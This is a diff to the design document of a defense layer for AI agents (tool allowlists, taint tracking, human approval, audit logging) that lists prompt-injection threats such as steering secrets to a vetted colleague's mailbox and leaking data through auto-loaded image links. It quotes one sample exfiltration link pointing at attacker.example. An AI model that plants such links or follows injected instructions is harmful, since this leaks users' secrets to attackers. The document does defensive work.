@@ -68,9 +68,9 @@ Cannot modify the defense layer, the policy, or the user's task.
 | Defense | Mechanism | Threats addressed |
 |---|---|---|
 | D1 Tool permissions | Per-task allowlist of tools, plus optional exact-value allowlists per argument | T3, T4, T5 |
-| D2 Taint tracking | Values carry labels (untrusted, sensitive). Unless the destination is operator-vetted, sensitive data may not leave through any outbound argument, and sends or deletions may not target anything chosen under untrusted influence | T1, T2, T5, T6, T7 |
+| D2 Taint tracking | Values carry labels (untrusted, sensitive). Sensitive data may not leave through any outbound argument unless the destination is cleared for sensitive data; sends or deletions may not target anything chosen under untrusted influence unless the destination is vetted; and an answer written under untrusted or sensitive influence may not link to unvetted sites | T1, T2, T5, T6, T7 |
 | D3 Approval gate | Sends and deletions require explicit human approval; the human sees exactly what will run. Default when no human is available: deny | T1, T3, T5 |
-| D4 Audit log | Structured JSON Lines record of every proposal, decision, and result. Sensitive values are redacted to a label set and a hash prefix, so the log is not itself a leak | T8 |
+| D4 Audit log | Structured JSON Lines record of every proposal, decision, and result. Sensitive values are reduced to their labels and sources, with no preview and no hash, so the log is not itself a leak | T8 |
 
 ### Policies
 
@@ -79,10 +79,29 @@ the operator has vetted (recipients, URLs, paths), and which kinds of action nee
 The policy is trusted because it is written before the run and nothing the model reads can
 change it.
 
-A vetted destination is safe even when the model was steered toward it, because the attacker
-can at most redirect data to a place the operator already approved. This is what keeps
-taint tracking useful: legitimate tasks that read untrusted content and then send to a known
-colleague still work.
+The policy separates two lists:
+
+- **Vetted destinations** (`trusted_destinations`): places the agent may be steered to. The
+  attacker can at most redirect an action to a place the operator already approved. This
+  keeps taint tracking useful: a task that reads untrusted content and then emails a known
+  colleague still works.
+- **Destinations cleared for sensitive data** (`cleared_for_sensitive`): the few places
+  allowed to receive secrets. Cleared destinations are also vetted.
+
+Before v0.1.1 a vetted destination could receive sensitive data. An attacker could then
+route a secret to a trusted colleague's mailbox, which may be shared, forwarded, or
+compromised (scenario `T1-secret-to-vetted-colleague`). Vetting now clears a place for
+steering only, not for secrets.
+
+### The answer is an action
+
+The final answer shown to the user is checked like a tool call. Chat interfaces that render
+images fetch them automatically, so a link such as `![](https://attacker.example/?d=SECRET)`
+in the answer delivers the secret without any tool call (scenario
+`T2-answer-link-exfiltration`). If the answer was written under untrusted or sensitive
+influence, taint tracking denies links to hosts that are not vetted, and the agent shows a
+withheld-answer notice instead. Showing the user their own sensitive data, with no outbound
+links, is allowed (scenario `B5-board-notes-summary`).
 
 ### Why more than one defense
 
@@ -96,8 +115,8 @@ colleague still work.
 
 | Threat | Scenario(s) |
 |---|---|
-| T1 Exfiltration by email | `T1-email-exfiltration`, `T1-email-exfiltration-broad-task` |
-| T2 Exfiltration through a network sink | `T2-url-exfiltration` |
+| T1 Exfiltration by email | `T1-email-exfiltration`, `T1-email-exfiltration-broad-task`, `T1-secret-to-vetted-colleague` |
+| T2 Exfiltration through a network sink | `T2-url-exfiltration`, `T2-answer-link-exfiltration` |
 | T3 Destructive misuse | `T3-destructive-misuse` |
 | T4 Out-of-scope tool use | `T1-email-exfiltration` (a read-only task tries to send) |
 | T5 Argument smuggling | `T5-phishing-from-your-account` |
@@ -105,7 +124,14 @@ colleague still work.
 | T7 Multi-step chains | `T7-secret-retyped-by-model` |
 | T8 Untraceable actions | Audit log tests (`tests/test_audit.py`) |
 
-Benign scenarios `B1` to `B4` measure the cost: normal tasks that must keep working.
+Benign scenarios `B1` to `B5` measure the cost: normal tasks that must keep working.
+
+Property tests (`tests/test_properties.py`) generate thousands of random tool-call sequences
+with every tool allowed and check three rules on what actually happened, without looking at
+labels: after the secret is read it never reaches an uncleared place (P1); after untrusted
+content is read no send or deletion targets an unvetted place (P2); and a tainted answer
+links only to vetted sites (P3). Each property is confirmed to fail when the defenses are
+removed.
 
 ## 7. Out of scope (v0.1)
 
@@ -126,15 +152,22 @@ Benign scenarios `B1` to `B4` measure the cost: normal tasks that must keep work
   ends up in the audit log. An early version of the approval gate copied full argument values
   into its reason and leaked sensitive data into the log that way; a test caught it. Reasons
   now name sensitive arguments without showing them, and the test suite checks the whole log
-  end to end for the confidential text.
+  end to end for the confidential text. Until v0.1.1 the log also stored a SHA-256 prefix of
+  every value, which let anyone with log access confirm a guessed secret offline; sensitive
+  values no longer get a hash.
 - **Replying to someone not known in advance.** If a task must email an address that only
   appears in untrusted content (for example, replying to whoever sent an invoice), taint
   tracking cannot tell it apart from an attacker-chosen address and denies it (scenario
   `B3-reply-to-vendor`). Mitigations: vet the address in the policy, or, in a future
   version, route such sends to a human instead of denying them.
 - **Approval coverage.** By default the approval gate covers sends and deletions. Fetching a
-  web page is not covered, yet a URL can carry data out (scenario `T2-url-exfiltration`).
-  Taint tracking covers this; the approval gate alone does not.
+  web page and answering the user are not covered, yet a URL or an image link can carry data
+  out (scenarios `T2-url-exfiltration`, `T2-answer-link-exfiltration`). Taint tracking covers
+  these; the approval gate alone does not.
+- **Link detection in answers.** The answer check finds explicit links (`http://`,
+  `https://`, and protocol-relative `//host`, in any letter case). A renderer that turns
+  other text into requests (bare domains, encoded URLs) needs a stricter check; the safest
+  renderer does not auto-load remote content at all.
 - **Policy quality.** Defenses are only as good as the per-task policy. An overly broad policy
   gives weak protection.
 - **Scripted model.** v0.1 results show the defenses hold under worst-case model behavior.
